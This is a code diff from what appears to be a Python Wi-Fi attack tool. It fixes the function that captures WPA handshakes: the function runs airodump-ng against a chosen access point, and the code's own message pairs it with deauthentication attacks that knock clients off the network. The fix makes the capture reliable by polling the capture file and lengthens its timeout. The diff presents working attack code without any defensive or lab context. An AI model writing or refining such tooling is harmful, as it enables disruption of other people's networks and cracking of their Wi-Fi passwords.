@@ -97,24 +97,38 @@ def deauth_clients(mon: str, bssid: str, count: int = 5, on_event=None) -> bool:
     return r.returncode == 0
 
 def capture_handshake(mon: str, bssid: str, channel: int, essid: str,
-                      timeout: int = 90, on_event=None) -> str | None:
+                      timeout: int = 180, on_event=None) -> str | None:
+    """Bug fix: this used to detect success by scanning airodump-ng's
+    PIPED stdout for the literal text "WPA handshake: <bssid>" -- but
+    airodump-ng is a redrawing TUI tool; once its stdout isn't a real
+    terminal, that text doesn't reliably show up as a plain scrolling
+    line the way a naive `for line in proc.stdout` expects (it's part of
+    a screen it normally redraws in place with cursor-control codes), so
+    the live check essentially never fired, and this just silently rode
+    out the full `timeout` every time regardless of whether a handshake
+    had actually already landed. Poll the .cap FILE itself instead, via
+    the same aircrack-ng check has_handshake() already uses -- a direct,
+    reliable signal straight from the real capture data, independent of
+    whatever airodump-ng happens to print to its stdout."""
     _require("airodump-ng")
     with tempfile.TemporaryDirectory() as tmp:
         prefix = os.path.join(tmp, "hs")
         say = (lambda m: on_event(m)) if on_event else (lambda m: None)
         say(f"capturing ch {channel} for {bssid} -- waiting for a handshake ...")
         proc = subprocess.Popen(["sudo", "airodump-ng", "-c", str(channel), "--bssid", bssid, "-w", prefix, mon],
-                                stdout=subprocess.PIPE, stderr=subprocess.DEVNULL, text=True, bufsize=1)
+                                stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
         cap_path = prefix + "-01.cap"
         start = time.time()
         try:
-            for line in proc.stdout:
-                if f"WPA handshake: {bssid}" in line:
+            got_it = False
+            while time.time() - start < timeout:
+                if os.path.exists(cap_path) and has_handshake(cap_path, bssid):
                     say("WPA handshake captured!")
+                    got_it = True
                     break
-                if time.time() - start > timeout:
-                    say("timed out -- press 'Disrupt network (deauth)' while capturing, or try again")
-                    break
+                time.sleep(2)
+            if not got_it:
+                say("timed out -- press 'Disrupt network (deauth)' while capturing, or try again")
         finally:
             proc.terminate(); proc.wait(timeout=10)
         if os.path.exists(cap_path) and has_handshake(cap_path, bssid):
